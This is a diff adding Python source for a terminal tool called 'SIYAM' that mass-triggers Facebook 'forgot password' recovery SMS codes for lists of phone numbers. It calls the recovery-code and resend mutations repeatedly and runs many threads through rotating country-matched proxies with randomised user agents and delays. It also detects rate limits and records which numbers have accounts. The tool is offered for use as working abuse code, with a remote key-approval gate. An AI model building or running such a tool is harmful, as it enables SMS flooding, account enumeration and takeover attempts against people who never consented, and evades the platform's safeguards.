+        accts = res.get("accounts") or []
+        redir = res.get("redirect_uri") or ""
+
+        cipher = ""
+        target_ok = False
+        if not accts and not redir:
+            cipher, t5 = _bloks_cipher(s, cfg, num, lang, wf)
+            if cipher:
+                target_ok = bool(phone_indices(t5, num)) or masked_tail_match(t5, num)
+            elif hard:
+                return "ERR", "graphql rejected"
+            else:
+                return "NOACC", "not found"
+
+        if redir:
+            init_ci = _ci_from(redir, "") or ci
+        elif cipher:
+            init_ci = cipher
+        else:
+            acc = accts[0] if len(accts) == 1 else None
+            if len(accts) > 1:
+                return "FAIL", "multiple accounts"
+            init_ci = (acc or {}).get("cipher") or (acc or {}).get("cipher_text") or ci
+        if not init_ci:
+            return "NOSMS", "no cipher"
+        if redir:
+            h["referer"] = ("https://" + host + redir) if redir.startswith("/") else redir
+
+        if not cipher:
+            try:
+                j2 = gql("CAAFBARInitiateViewRootQuery", "29837221349198119",
+                         {"params": {"cipher": init_ci,
+                                     "login_ids": {"waterfall_id": wf}, "waterfall_id": wf}})
+            except Exception:
+                return "ERR", "initiate failed"
+            iv = (j2.get("data") or {}).get("caa_ar_fb_initiate_view") or {}
+            cipher = iv.get("cipher") or init_ci
+            if not cipher:
+                return "NOSMS", "recovery options unavailable"
+            target_ok = target_ok or masked_tail_match(json.dumps(iv), num)
+
+        verified = None
+        fallback = None
+        last_err = ""
+        for mi, method in enumerate(methods):
+            try:
+                j3 = gql("useCAASendRecoveryCodeMutation", "25714184854871712",
+                         {"input": {"actor_id": "0", "client_mutation_id": str(mi + 1),
+                                    "access_flow_version": "pre_mt_behavior", "cipher": cipher,
+                                    "event_request_id": str(uuid.uuid4()),
+                                    "recover_method": method, "waterfall_id": wf},
+                          "scale": 1})
+            except Exception as e:
+                last_err = str(e)[:40]
+                continue
+            cr = (j3.get("data") or {}).get("caa_ar_fb_send_confirmation_code") or {}
+            red = cr.get("redirect_uri") or ""
+            err = cr.get("error_message")
+            if err:
+                last_err = str(err)
+            if red and "/recover/code/" in red:
+                hit = masked_tail_match(red, num) or target_ok
+                if hit:
+                    verified = (method, red)
+                    break
+                if fallback is None:
+                    fallback = (method, red)
+            time.sleep(random.uniform(0.5, 1.1))
+
+        pick = verified or fallback
+        if not pick:
+            e = last_err.lower()
+            if "too many" in e or "limit" in e or "cooldown" in e:
+                return "CAP", last_err
+            return "FAIL", last_err or "send failed"
+
+        method, red = pick
+        mc = re.search(r"ci=([^&]+)", red)
+        cci = unquote(mc.group(1)) if mc else cipher
+        try:
+            s.get(("https://" + host + red) if red.startswith("/") else red,
+                  timeout=cfg["timeout"], allow_redirects=True,
+                  headers={"accept-language": lang, "referer": loc})
+        except Exception:
+            pass
+
+        note = "sms" + (" verified" if verified else " unverified")
+        if warn:
+            note += " · " + warn
+        for i in range(1, max(0, int(cfg["resend"])) + 1):
+            lo = float(cfg.get("resend_wait_min", 28))
+            hi = float(cfg.get("resend_wait_max", 48))
+            time.sleep(random.uniform(min(lo, hi), max(lo, hi)))
+            try:
+                jr = gql("useCAACodeResendMutation", "26721695507419072",
+                         {"input": {"actor_id": "0",
+                                    "client_mutation_id": str(i + 20),
+                                    "access_flow_version": "pre_mt_behavior",
+                                    "cipher": cci, "waterfall_id": wf},
+                          "scale": 1})
+                ok = ((jr.get("data") or {}).get("caa_ar_code_entry_resend") or {}).get("resend_success")
+                note += (" · r%d ok" % i) if ok else (" · r%d skip" % i)
+            except Exception:
+                note += " · r%d err" % i
+        return ("SENT" if verified else "UNVER"), note
+    except Exception as e:
+        msg = "%s: %s" % (type(e).__name__, str(e)[:60])
+        return ("PXY" if is_proxy_err(msg) else "ERR"), msg
+    finally:
+        try:
+            s.close()
+        except Exception:
+            pass
+
+def run_engine(num, cfg, px):
+    e = cfg.get("engine")
+    if e == "code_lite":
+        return engine_mobile(num, cfg, px, lite=True, route="lite")
+    if e == "browser":
+        return engine_web(num, cfg, px)
+    if e == "messenger":
+        return engine_mobile(num, cfg, px, route="messenger")
+    return engine_mobile(num, cfg, px)
+
+# ─────────────────────────── storage ───────────────────────────
+def save_result(num, status, note):
+    try:
+        with open(RESULT_FILE, "a", encoding="utf-8") as f:
+            f.write("%s|%s|%s\n" % (num, status, note or ""))
+        _chmod600(RESULT_FILE)
+    except Exception:
+        pass
+    if status == "SENT":
+        try:
+            seen = False
+            if os.path.exists(SENT_FILE):
+                with open(SENT_FILE, encoding="utf-8", errors="ignore") as f:
+                    seen = any(l.strip() == num for l in f)
+            if not seen:
+                with open(SENT_FILE, "a", encoding="utf-8") as f:
+                    f.write(num + "\n")
+                _chmod600(SENT_FILE)
+        except Exception:
+            pass
+
+def load_numbers_file(path):
+    out = []
+    try:
+        with open(path, errors="ignore") as f:
+            for l in f:
+                d = re.sub(r"\D", "", l)
+                if d and ("+" + d) not in out:
+                    out.append("+" + d)
+    except Exception as e:
+        dlog("load %s" % e)
+    return out
+
+def load_done():
+    try:
+        with open(RESULT_FILE, encoding="utf-8", errors="ignore") as f:
+            return {l.split("|")[0].strip() for l in f if l.strip()}
+    except Exception:
+        return set()
+
+# ─────────────────────────── worker ───────────────────────────
+TAGS = {"SENT": ("▐ SENT", OKGOLD), "UNVER": ("▐ UNVERIFIED", AMBER),
+        "NOACC": ("▐ NO ACCOUNT", BRONZE), "NOSMS": ("▐ NO SMS", AMBER),
+        "CAP": ("▐ RATE LIMIT", AMBER), "GEO": ("▐ IP MISMATCH", CY),
+        "PXY": ("▐ BAD PROXY", AMBER), "FAIL": ("▐ FAIL", BURNT),
+        "ERR": ("▐ ERROR", BURNT)}
+
+def progress_text():
+    d, t = stats["done"], batch_total
+    if t <= 0:
+        return ""
+    pct = (100.0 * d / t) if t else 0
+    return (GY + "  " + bar(d / t) + GY + "  %d/%d  " % (d, t) + R +
+            DIM + "%.0f%%" % pct + R)
+
+def handle(num, cfg):
+    bump("total")
+    num = normalize_num(num, cfg)
+    if len(re.sub(r"\D", "", num)) < 8:
+        bump("noacc"); bump("done")
+        save_result(num or "?", "NOACC", "bad number")
+        with lock:
+            _line("  %s%s%s  %s  %sbad number%s" % (BRONZE, num or "?", R,
+                                                   TAGS["NOACC"][0], DIM, R))
+            _status(progress_text())
+        return "NOACC"
+
+    num_iso = iso_of(cc_of(num))
+    tries = max(1, int(cfg["retries"]) + 1)
+    pxy_try = 0
+    geo_try = 0
+    attempt = 0
+    last = ("ERR", "no attempt")
+
+    while attempt < tries:
+        px = next_proxy(cfg, num_iso)
+        try:
+            st, note = run_engine(num, cfg, px)
+        except Exception as e:
+            msg = "%s: %s" % (type(e).__name__, str(e)[:60])
+            st, note = ("PXY" if is_proxy_err(msg) else "ERR"), msg
+        finally:
+            release_proxy(px)
+        last = (st, note)
+
+        if st == "PXY":
+            mark_fail(px)
+            if cfg["proxy_mode"] == "file" and pxy_try < 8 and count_alive():
+                pxy_try += 1
+                time.sleep(random.uniform(0.3, 1.0))
+                continue
+        if st == "GEO":
+            if cfg["proxy_mode"] == "file" and geo_try < 8 and count_alive():
+                geo_try += 1
+                continue
+
+        attempt += 1
+        if st in ("SENT", "UNVER", "NOACC", "NOSMS", "CAP"):
+            break
+        if attempt < tries:
+            time.sleep(random.uniform(1.5, 3.5))
+
+    st, note = last
+    key = st.lower()
+    bump(key if key in stats else "err")
+    bump("done")
+    save_result(num, st, note)
+    tag, col = TAGS.get(st, TAGS["ERR"])
+    with lock:
+        _line("  %s%s%s  %s%s%s  %s%s%s" % (col, num, R, col, tag, R,
+                                           DIM, note[:44], R))
+        _status(progress_text())
+    return st
+
+def run_batch(nums, cfg):
+    global batch_total
+    nums = [n for n in dict.fromkeys(nums) if n]
+    if not nums:
+        w(BURNT + "  no numbers." + R); pause(); return
+    stats.update({k: 0 for k in stats})
+    batch_total = len(nums)
+    clr()
+    w(B + GOLD + "  ◤ ENGINE STARTED ◢" + R)
+    rule()
+    w(GY + "  channel " + R + BRIGHT + chan_label(cfg) + R +
+      GY + "   delivery " + R + BRIGHT + ("sms only" if cfg.get("sms_only", True) else "any") + R)
+    if cfg["engine"] == "browser":
+        w(GY + "  browser " + R + BRIGHT + BROWSERS.get(cfg["browser"], {}).get("label", "random") + R)
+    w(GY + "  country " + R + BRIGHT + country_label(cfg) + R)
+    w(GY + "  threads " + R + BRIGHT + str(cfg["threads"]) + R +
+      GY + "   ip " + R + BRIGHT + cfg["proxy_mode"] + R +
+      GY + "   geo " + R + BRIGHT + ("strict" if cfg["strict_geo"] else "soft") + R)
+    w(GY + "  resend  " + R + BRIGHT + str(cfg["resend"]) + R +
+      GY + "   queue " + R + GOLD + str(len(nums)) + R)
+    if cfg["proxy_mode"] == "file":
+        if not proxy_list:
+            w(AMBER + "  warning: proxies.txt empty -> direct" + R)
+        else:
+            alive, dead = prescan_proxies()
+            w(GY + "  proxies " + R + OKGOLD + str(alive) + R + GY + " alive / " +
+              R + BURNT + str(dead) + R + GY + " dead" + R)
+    rule(); w()
+
+    def job(n):
+        time.sleep(random.uniform(0, cfg["delay"]))
+        try:
+            return handle(n, cfg)
+        except Exception as e:
+            dlog("job %s" % e)
+            return "ERR"
+
+    with ThreadPoolExecutor(max_workers=max(1, int(cfg["threads"]))) as ex:
+        list(ex.map(job, nums))
+
+    _status("")
+    w()
+    rule("━", WIDTH + 2, GOLD)
+    w(B + "  DONE  " + R + OKGOLD + "%d sent" % stats["sent"] + R +
+      GY + "  " + AMBER + "%d unverified" % stats["unver"] + R +
+      GY + "  " + BRONZE + "%d noacc" % stats["noacc"] + R +
+      GY + "  " + AMBER + "%d cap" % stats["cap"] + R +
+      GY + "  " + CY + "%d geo" % stats["geo"] + R +
+      GY + "  " + AMBER + "%d proxy" % stats["pxy"] + R +
+      GY + "  " + BURNT + "%d fail" % (stats["fail"] + stats["err"]) + R)
+    rule("━", WIDTH + 2, GOLD)
+    w(GY + "  results " + R + DIM + RESULT_FILE + R)
+    w(GY + "  sent    " + R + DIM + SENT_FILE + R)
+    pause()
+
+# ─────────────────────────── ui ───────────────────────────
+BANNER = [" ███████╗██╗██╗   ██╗ █████╗ ███╗   ███╗",
+          " ██╔════╝██║╚██╗ ██╔╝██╔══██╗████╗ ████║",
+          " ███████╗██║ ╚████╔╝ ███████║██╔████╔██║",
+          " ╚════██║██║  ╚██╔╝  ██╔══██║██║╚██╔╝██║",
+          " ███████║██║   ██║   ██║  ██║██║ ╚═╝ ██║",
+          " ╚══════╝╚═╝   ╚═╝   ╚═╝  ╚═╝╚═╝     ╚═╝"]
+
+SHOWN = False
+
+def banner(animate=False):
+    global WIDTH, SHOWN
+    WIDTH = _tw()
+    clr()
+    total = WIDTH + 4
+    if animate and not NOCOLOR:
+        for i in range(0, total + 1, 2):
+            sys.stdout.write("\033[2K\r" + GY + "  ╭" + "─" * i + R)
+            sys.stdout.flush()
+            time.sleep(0.007)
+        w(GY + "  ╭" + "─" * total + "╮" + R)
+    else:
+        w(GY + "  ╭" + "─" * total + "╮" + R)
+
+    cols = [BRIGHT, BRIGHT, GOLD, AMBER, BRONZE, BRONZE]
+    for i, (ln, c) in enumerate(zip(BANNER, cols)):
+        if animate and not NOCOLOR:
+            for pad in range(0, 3):
+                sys.stdout.write("\033[2K\r" + GY + "  │ " + R + " " * pad + B + c + ln + R)
+                sys.stdout.flush()
+                time.sleep(0.012)
+            w(GY + "  │ " + R + B + c + ln + R)
+        else:
+            w(GY + "  │ " + R + B + c + ln + R)
+    w(GY + "  ├" + "─" * total + "┤" + R)
+    w(GY + "  │ " + R + B + AMBER + "O T P" + R + GY + "  ·  " + DIM +
+      "forgot-password sender" + R)
+    w(GY + "  │ " + R + DIM + "engine " + R + BRIGHT +
+      ("mobile CAA" if HAVE_CFFI else "mobile") + R + DIM + "  ·  v3.2" + R)
+    w(GY + "  ╰" + "─" * total + "╯" + R)
+    w()
+    SHOWN = True
+
+def boot():
+    clr()
+    w()
+    steps = ["core", "tls", "profiles", "routes", "ready"]
+    for i, name in enumerate(steps, 1):
+        spin_start(name)
+        time.sleep(0.20)
+        spin_stop()
+        w("  " + OKGOLD + "✓" + R + " " + DIM + name + R + GY +
+          "   " + bar(i / len(steps), 18) + R)
+        time.sleep(0.04)
+    time.sleep(0.16)
+    banner(animate=True)
+
+def menu(cfg):
+    banner(animate=False)
+    w(GY + "  channel " + R + BRIGHT + chan_label(cfg) + R +
+      GY + "   delivery " + R + BRIGHT + ("sms only" if cfg.get("sms_only", True) else "any") + R)
+    w(GY + "  country " + R + BRIGHT + country_label(cfg) + R)
+    if cfg["engine"] == "browser":
+        w(GY + "  browser " + R + BRIGHT + BROWSERS.get(cfg["browser"], {}).get("label", "random") + R)
+    w()
+    items = [
+        ("1", OKGOLD, "Forget OTP  ·  numbers.txt"),
+        ("2", BRIGHT, "Forget OTP  ·  paste numbers"),
+        ("3", GOLD, "Load numbers from path"),
+        ("4", TEAL, "Channel  ·  sms / lite / browser / messenger"),
+        ("5", TEAL, "Country code"),
+        ("6", TEAL, "Browser"),
+        ("7", GOLD, "Settings"),
+        ("8", GOLD, "Language"),
+        ("9", GOLD, "IP / proxy"),
+        ("d", GOLD, "Diagnose"),
+        ("r", GOLD, "Show results"),
+        ("0", BURNT, "Exit"),
+    ]
+    w(GY + "  ╭─ " + R + B + GOLD + "MAIN MENU" + R + " " +
+      GY + "─" * max(2, WIDTH - 8) + "╮" + R)
+    for k, col, label in items:
+        line = "  [%s]  %s" % (k, label)
+        pad = max(1, WIDTH + 3 - len(line))
+        w(GY + "  │" + R + col + "  [%s]" % k + R + "  " + col + label + R +
+          " " * pad + GY + "│" + R)
+        if k == "1":
+            n = len(load_numbers_file(NUMBER_FILE)) if os.path.exists(NUMBER_FILE) else 0
+            line = "       file %d nums" % n
+            pad = max(1, WIDTH + 3 - len(line))
+            w(GY + "  │" + R + DIM + line + R + " " * pad + GY + "│" + R)
+    w(GY + "  ╰" + "─" * (WIDTH + 4) + "╯" + R)
+    w()
+    try:
+        return input(AMBER + "  ▸ " + R).strip().lower()
+    except EOFError:
+        return "0"
+
+# ─────────── pre-flight ───────────
+def step_browser(cfg):
+    banner()
+    w(B + GOLD + "  BROWSER" + R); rule()
+    for i, k in enumerate(BROWSER_ORDER, 1):
+        w(GY + "  %d  " % i + R + BRIGHT + BROWSERS[k]["label"] + R)
+    w(GY + "  %d  " % (len(BROWSER_ORDER) + 1) + R + OKGOLD + "random" + R)
+    w()
+    w(GY + "  now " + R + BRIGHT + BROWSERS.get(cfg["browser"], {}).get("label", "random") + R)
+    w()
+    c = input(AMBER + "  ▸ choose, Enter=keep : " + R).strip()
+    if c == str(len(BROWSER_ORDER) + 1):
+        cfg["browser"] = "random"
+    elif c.isdigit() and 1 <= int(c) <= len(BROWSER_ORDER):
+        cfg["browser"] = BROWSER_ORDER[int(c) - 1]
+    save_cfg(cfg)
+
+def screen_country(cfg):
+    page = 0
+    pages = max(1, (len(COUNTRIES) + PAGE - 1) // PAGE)
+    while True:
+        banner()
+        w(B + GOLD + "  COUNTRY CODE" + R); rule()
+        w(GY + "  now " + R + BRIGHT + country_label(cfg) + R)
+        w(DIM + "  dial code · iso (it) · name (ital) · r7 row · n/p page · 0 back" + R)
+        w()
+        start = page * PAGE
+        rows = COUNTRIES[start:start + PAGE]
+        for i, (c, iso, name) in enumerate(rows, 1):
+            sel = "●" if c == str(cfg.get("default_cc")) else " "
+            w("  %s%s%2d%s  %s+%-4s%s  %s%-20s%s %s%s%s" % (
+                OKGOLD, sel, i, R, GOLD, c, R, BRIGHT, name, R, DIM, iso, R))
+        w()
+        w(GY + "  page %d/%d" % (page + 1, pages) + R)
+        w()
+        q = input(AMBER + "  ▸ " + R).strip()
+        if not q:
+            continue
+        if q == "0":
+            return
+        if q.lower() == "n":
+            page = min(pages - 1, page + 1); continue
+        if q.lower() == "p":
+            page = max(0, page - 1); continue
+        hit = None
+        if q.lower().startswith("r") and q[1:].isdigit():
+            i = int(q[1:])
+            if 1 <= i <= len(rows):
+                hit = rows[i - 1]
+        if not hit:
+            hit = find_country(q)
+        if not hit:
+            w(BURNT + "  no match." + R); time.sleep(0.7); continue
+        c, iso, name = hit
+        cfg["default_cc"] = c
+        cfg["default_iso"] = iso
+        cfg["lang_mode"] = "auto"
+        save_cfg(cfg)
+        w(OKGOLD + "  set " + name + " (+" + c + ")" + R)
+        time.sleep(0.6)
+        return
+
+def screen_channel(cfg):
+    banner()
+    w(B + GOLD + "  CHANNEL" + R); rule()
+    w(DIM + "  route only — code always goes out by SMS" + R)
+    w()
+    for i, k in enumerate(CHANNEL_ORDER, 1):
+        mark = "●" if cfg["engine"] == k else " "
+        col = OKGOLD if cfg["engine"] == k else BRIGHT
+        w("  %s%s%d%s  %s%s%s" % (OKGOLD, mark, i, R, col, CHANNELS[k], R))
+    w()
+    w(GY + "  now " + R + BRIGHT + chan_label(cfg) + R)
+    w()
+    c = input(AMBER + "  ▸ [1-4, Enter=keep] : " + R).strip()
+    if c.isdigit() and 1 <= int(c) <= len(CHANNEL_ORDER):
+        cfg["engine"] = CHANNEL_ORDER[int(c) - 1]
+        save_cfg(cfg)
+        w(OKGOLD + "  channel " + CHANNELS[cfg["engine"]] + R)
+        if cfg["engine"] == "browser":
+            w(GY + "  browser profile:" + R)
+            time.sleep(0.5)
+            step_browser(cfg)
+        time.sleep(0.4)
+        return
+
+def step_proxy(cfg):
+    while True:
+        banner()
+        w(B + GOLD + "  IP / PROXY" + R); rule()
+        w(GY + "  1  direct   ·  2  file   ·  3  single   ·  4  test" + R)
+        w()
+        good, bad = proxy_report()
+        w(GY + "  now    " + R + BRIGHT + cfg["proxy_mode"] + R)
+        w(GY + "  parsed " + R + OKGOLD + str(good) + R + GY + " ok / " +
+          R + BURNT + str(bad) + R + GY + " bad" + R)
+        if proxy_list:
+            w(GY + "  alive  " + R + OKGOLD + str(count_alive()) + R + GY + " / " +
+              R + str(len(proxy_list)) + R)
+        w()
+        w(DIM + "  host:port | host:port:user:pass | user:pass@host:port | socks5://" + R)
+        w()
+        c = input(AMBER + "  ▸ choose, Enter=keep : " + R).strip()
+        if c == "1":
+            cfg["proxy_mode"] = "direct"; save_cfg(cfg); return
+        if c == "2":
+            cfg["proxy_mode"] = "file"; save_cfg(cfg)
+            alive, dead = prescan_proxies()
+            w(GY + "  proxies " + R + OKGOLD + str(alive) + R + GY + " alive / " +
+              R + BURNT + str(dead) + R + GY + " dead" + R)
+            pause(); return
+        if c == "3":
+            p = input(GY + "  proxy : " + R).strip()
+            pp = parse_proxy(p)
+            if pp:
+                cfg["proxy_single"] = pp; cfg["proxy_mode"] = "single"; save_cfg(cfg)
+                spin_start("testing proxy")
+                try:
+                    r = plain_requests.get("https://ipinfo.io/json",
+                                           proxies={"http": pp, "https": pp},
+                                           timeout=10, verify=False)
+                    j = r.json(); set_geo(pp, (j.get("country") or "").upper())
+                    spin_stop()
+                    w(OKGOLD + "  alive " + str(j.get("country")) + " " + str(j.get("ip")) + R)
+                except Exception as e:
+                    spin_stop(); mark_dead(pp)
+                    w(BURNT + "  dead " + str(e)[:50] + R)
+                pause(); return
+            w(BURNT + "  invalid format" + R); pause()
+        if c == "4":
+            screen_proxytest(); continue
+        if not c:
+            return
+
+def preflight(cfg, title):
+    banner()
+    w(B + GOLD + "  " + title + R); rule()
+    w(GY + "  channel " + R + BRIGHT + chan_label(cfg) + R +
+      GY + "   delivery " + R + BRIGHT + ("sms only" if cfg.get("sms_only", True) else "any") + R)
+    w(GY + "  country " + R + BRIGHT + country_label(cfg) + R)
+    if cfg["engine"] == "browser":
+        w(GY + "  browser " + R + BRIGHT + BROWSERS.get(cfg["browser"], {}).get("label", "random") + R)
+    w(GY + "  ip mode " + R + BRIGHT + cfg["proxy_mode"] + R)
+    w()
+    w(GY + "  Enter=start · h=channel · c=country · b=browser · p=proxy · 0=back" + R); w()
+    c = input(AMBER + "  ▸ " + R).strip().lower()
+    if c == "0":
+        return False
+    if c == "h":
+        screen_channel(cfg); return preflight(cfg, title)
+    if c == "c":
+        screen_country(cfg); return preflight(cfg, title)
+    if c == "b":
+        step_browser(cfg); return preflight(cfg, title)
+    if c == "p":
+        step_proxy(cfg); return preflight(cfg, title)
+    return True
+
+def screen_settings(cfg):
+    banner()
+    w(B + GOLD + "  SETTINGS" + R); rule()
+    w(GY + "  channel %s · delivery %s · country %s · browser %s" %
+      (chan_label(cfg), "sms only" if cfg.get("sms_only", True) else "any",
+       country_label(cfg), cfg["browser"]) + R)
+    w(GY + "  threads %s · delay %s · timeout %s · retries %s" %
+      (cfg["threads"], cfg["delay"], cfg["timeout"], cfg["retries"]) + R)
+    w(GY + "  resend %s (%s-%ss) · strict %s · rotateUA %s" %
+      (cfg["resend"], cfg["resend_wait_min"], cfg["resend_wait_max"],
+       cfg["strict_geo"], cfg["rotate_ua"]) + R)
+    w()
+    t = input(GY + "  threads [keep] : " + R).strip()
+    if t.isdigit():
+        cfg["threads"] = max(1, int(t))
+    d = input(GY + "  delay sec [keep] : " + R).strip()
+    if d.replace(".", "", 1).isdigit():
+        cfg["delay"] = float(d)
+    to = input(GY + "  timeout [keep] : " + R).strip()
+    if to.isdigit():
+        cfg["timeout"] = max(10, int(to))
+    rs = input(GY + "  resend count [keep] : " + R).strip()
+    if rs.isdigit():
+        cfg["resend"] = max(0, int(rs))
+    rl = input(GY + "  resend wait min [keep] : " + R).strip()
+    if rl.isdigit():
+        cfg["resend_wait_min"] = max(5, int(rl))
+    rh = input(GY + "  resend wait max [keep] : " + R).strip()
+    if rh.isdigit():
+        cfg["resend_wait_max"] = max(cfg["resend_wait_min"], int(rh))
+    so = input(GY + "  sms only on/off [keep] : " + R).strip().lower()
+    if so in ("on", "off"):
+        cfg["sms_only"] = so == "on"
+    sg = input(GY + "  strict ip on/off [keep] : " + R).strip().lower()
+    if sg in ("on", "off"):
+        cfg["strict_geo"] = sg == "on"
+    ru = input(GY + "  rotate UA on/off [keep] : " + R).strip().lower()
+    if ru in ("on", "off"):
+        cfg["rotate_ua"] = ru == "on"
+    rt = input(GY + "  retries [keep] : " + R).strip()
+    if rt.isdigit():
+        cfg["retries"] = max(0, int(rt))
+    save_cfg(cfg)
+    w(OKGOLD + "  saved." + R); pause()
+
+def screen_lang(cfg):
+    banner()
+    w(B + GOLD + "  LANGUAGE" + R); rule()
+    w(GY + "  1 auto · 2 rotate · 3 fixed" + R)
+    w(GY + "  now " + R + BRIGHT + cfg["lang_mode"] + " " + cfg["lang_fixed"] + R); w()
+    c = input(AMBER + "  ▸ [1-3, keep] : " + R).strip()
+    if c == "1":
+        cfg["lang_mode"] = "auto"
+    elif c == "2":
+        cfg["lang_mode"] = "rotate"
+    elif c == "3":
+        cfg["lang_mode"] = "fixed"
+        f = input(GY + "  header e.g. en-US : " + R).strip()
+        if f:
+            cfg["lang_fixed"] = f
+    save_cfg(cfg)
+    w(OKGOLD + "  saved." + R); pause()
+
+def screen_ip(cfg):
+    while True:
+        banner()
+        w(B + GOLD + "  IP / PROXY" + R); rule()
+        w(GY + "  1 direct · 2 file · 3 single · 4 country rewrite · 5 strict · 6 test" + R)
+        w()
+        good, bad = proxy_report()
+        w(GY + "  now    " + R + BRIGHT + cfg["proxy_mode"] + R)
+        w(GY + "  strict " + R + BRIGHT + str(cfg["strict_geo"]) + R)
+        w(GY + "  parsed " + R + OKGOLD + str(good) + R + GY + " ok / " +
+          R + BURNT + str(bad) + R + GY + " bad" + R)
+        if cfg["proxy_single"]:
+            w(GY + "  single " + R + DIM + (parse_proxy(cfg["proxy_single"]) or "invalid") + R)
+        w()
+        c = input(AMBER + "  ▸ [1-6, back] : " + R).strip()
+        if c == "1":
+            cfg["proxy_mode"] = "direct"
+        elif c == "2":
+            cfg["proxy_mode"] = "file"
+        elif c == "3":
+            p = input(GY + "  proxy : " + R).strip()
+            pp = parse_proxy(p)
+            if pp:
+                cfg["proxy_single"] = pp; cfg["proxy_mode"] = "single"
+                w(OKGOLD + "  parsed " + pp + R)
+            else:
+                w(BURNT + "  invalid format" + R)
+            pause(); save_cfg(cfg); continue
+        elif c == "4":
+            cc = input(GY + "  new 2-letter code : " + R).strip().lower()
+            if len(cc) == 2 and cc.isalpha():
+                try:
+                    with open(PROXY_FILE) as f:
+                        txt = f.read()
+                    txt = re.sub(r"_custom_zone_[a-z]{2}_st_", "_custom_zone_%s_st_" % cc, txt)
+                    txt = re.sub(r"-region-[a-z]{2}:", "-region-%s:" % cc, txt)
+                    txt = re.sub(r"-country-[a-z]{2}:", "-country-%s:" % cc, txt)
+                    with open(PROXY_FILE, "w") as f:
+                        f.write(txt)
+                    w(OKGOLD + "  proxies set to " + cc.upper() + R)
+                except Exception as e:
+                    w(BURNT + "  %s" % e + R)
+            pause(); continue
+        elif c == "5":
+            cfg["strict_geo"] = not cfg["strict_geo"]
+        elif c == "6":
+            screen_proxytest(); continue
+        elif not c:
+            save_cfg(cfg); return
+        save_cfg(cfg)
+        if c in ("1", "2", "3", "5"):
+            w(OKGOLD + "  saved." + R); pause()
+
+def screen_proxytest():
+    banner()
+    w(B + GOLD + "  PROXY TEST" + R); rule()
+    pl = load_proxies()
+    if not pl:
+        w(BURNT + "  proxies.txt empty" + R); pause(); return
+    w(GY + "  testing %d..." % len(pl[:40]) + R); w()
+    ok = 0
+    for p in pl[:40]:
+        try:
+            r = plain_requests.get("https://ipinfo.io/json", proxies={"http": p, "https": p},
+                                   timeout=8, verify=False)
+            j = r.json(); set_geo(p, (j.get("country") or "").upper())
+            w("  " + OKGOLD + "OK  " + R + DIM + p + R + GY + "  -> " + R +
+              BRIGHT + str(j.get("country")) + " " + str(j.get("ip")) + R)
+            ok += 1
+        except Exception as e:
+            mark_dead(p)
+            w("  " + BURNT + "BAD " + R + DIM + p + R + GY + "  " + str(e)[:40] + R)
+    w()
+    w(GY + "  alive " + R + OKGOLD + str(ok) + R + GY + " / " + R + str(len(pl[:40])) + R)
+    pause()
+
+def screen_diag(cfg):
+    banner()
+    w(B + GOLD + "  DIAGNOSE" + R); rule()
+    w(GY + "  curl_cffi " + R + (OKGOLD + "ok" + R if HAVE_CFFI else BURNT + "missing" + R))
+    good, bad = proxy_report()
+    w(GY + "  proxies   " + R + OKGOLD + str(good) + R + GY + " ok / " +
+      R + BURNT + str(bad) + R + GY + " bad" + R)
+    w(GY + "  channel   " + R + BRIGHT + chan_label(cfg) + R)
+    w(GY + "  country   " + R + BRIGHT + country_label(cfg) + R)
+    w()
+    num = input(GY + "  test number [skip] : " + R).strip()
+    if num:
+        raw = num
+        num = normalize_num(num, cfg)
+        w(GY + "  normalized " + R + BRIGHT + num + R)
+        if re.sub(r"\D", "", raw) != re.sub(r"\D", "", num):
+            w(DIM + "  (digits changed — check country)" + R)
+        px = next_proxy(cfg, iso_of(cc_of(num)))
+        spin_start("probing")
+        try:
+            st, note = run_engine(num, cfg, px)
+        finally:
+            spin_stop(); release_proxy(px)
+        col = TAGS.get(st, TAGS["ERR"])[1]
+        w("  -> " + col + st + R + "  " + DIM + note + R)
+    pause()
+
+def screen_results():
+    banner()
+    w(B + GOLD + "  RESULTS" + R); rule()
+    if not os.path.exists(RESULT_FILE):
+        w(GY + "  empty." + R); pause(); return
+    cnt = {}
+    with open(RESULT_FILE, encoding="utf-8", errors="ignore") as f:
+        for l in f:
+            if "|" in l:
+                s = l.split("|")[1]
+                cnt[s] = cnt.get(s, 0) + 1
+    for k, v in sorted(cnt.items(), key=lambda x: -x[1]):
+        col = TAGS.get(k, TAGS["ERR"])[1]
+        w("  " + col + k + R + GY + " : " + R + BRIGHT + str(v) + R)
+    w(); w(GY + "  file " + R + DIM + RESULT_FILE + R)
+    pause()
+
+def screen_paste(cfg):
+    banner()
+    w(B + GOLD + "  FORGET OTP  ·  PASTE" + R); rule()
+    w(GY + "  one per line, empty line = done" + R); w()
+    nums = []
+    while True:
+        try:
+            raw = input(BRIGHT + "  #%d : " % (len(nums) + 1) + R).strip()
+        except EOFError:
+            break
+        if not raw:
+            if nums:
+                break
+            continue
+        d = re.sub(r"\D", "", raw)
+        if d:
+            nums.append("+" + d)
+    if nums and preflight(cfg, "FORGET OTP  ·  PASTE"):
+        run_batch(nums, cfg)
+
+# ─────────────────────────── ACCESS GATE ───────────────────────────
+RED  = _c("\033[38;5;196m")
+GRN  = _c("\033[38;5;46m")
+DRED = _c("\033[38;5;88m")
+DGRN = _c("\033[38;5;28m")
+
+APPROVAL_URL = "https://raw.githubusercontent.com/siyamtool-dev/siyamfbf.py/refs/heads/main/Approval.txt"
+KEY_CACHE    = os.path.join(BASE, ".siyam_key")
+
+_ANSI = re.compile(r"\033\[[0-9;]*m")
+
+_FONT = {
+    "S": ["█████", "██   ", "█████", "   ██", "█████"],
+    "I": ["█████", "  ██ ", "  ██ ", "  ██ ", "█████"],
+    "Y": ["██ ██", "██ ██", " ███ ", "  ██ ", "  ██ "],
+    "A": [" ███ ", "██ ██", "█████", "██ ██", "██ ██"],
+    "M": ["██ ██", "█████", "█ █ █", "██ ██", "██ ██"],
+}
+
+def _banner_rows(word="SIYAM"):
+    gw, gap, h = 5, 1, 5
+    width = len(word) * gw + (len(word) - 1) * gap
+    kind = [[" "] * (width + 1) for _ in range(h + 1)]
+    x = 0
+    for ch in word:
+        rows = _FONT[ch]
+        for r in range(h):
+            for c in range(gw):
+                if rows[r][c] != " ":
+                    kind[r][x + c] = "L"
+        x += gw + gap
+    for r in range(h):
+        for c in range(width + 1):
+            if kind[r][c] == "L" and kind[r + 1][c + 1] == " ":
+                kind[r + 1][c + 1] = "S"
+    return kind, width, h
+
+def _draw_banner(word="SIYAM"):
+    kind, width, h = _banner_rows(word)
+    pad = max(0, (WIDTH - width) // 2)
+    for r in range(h + 1):
+        out = []
+        for c in range(width + 1):
+            k = kind[r][c]
+            if k == "L":
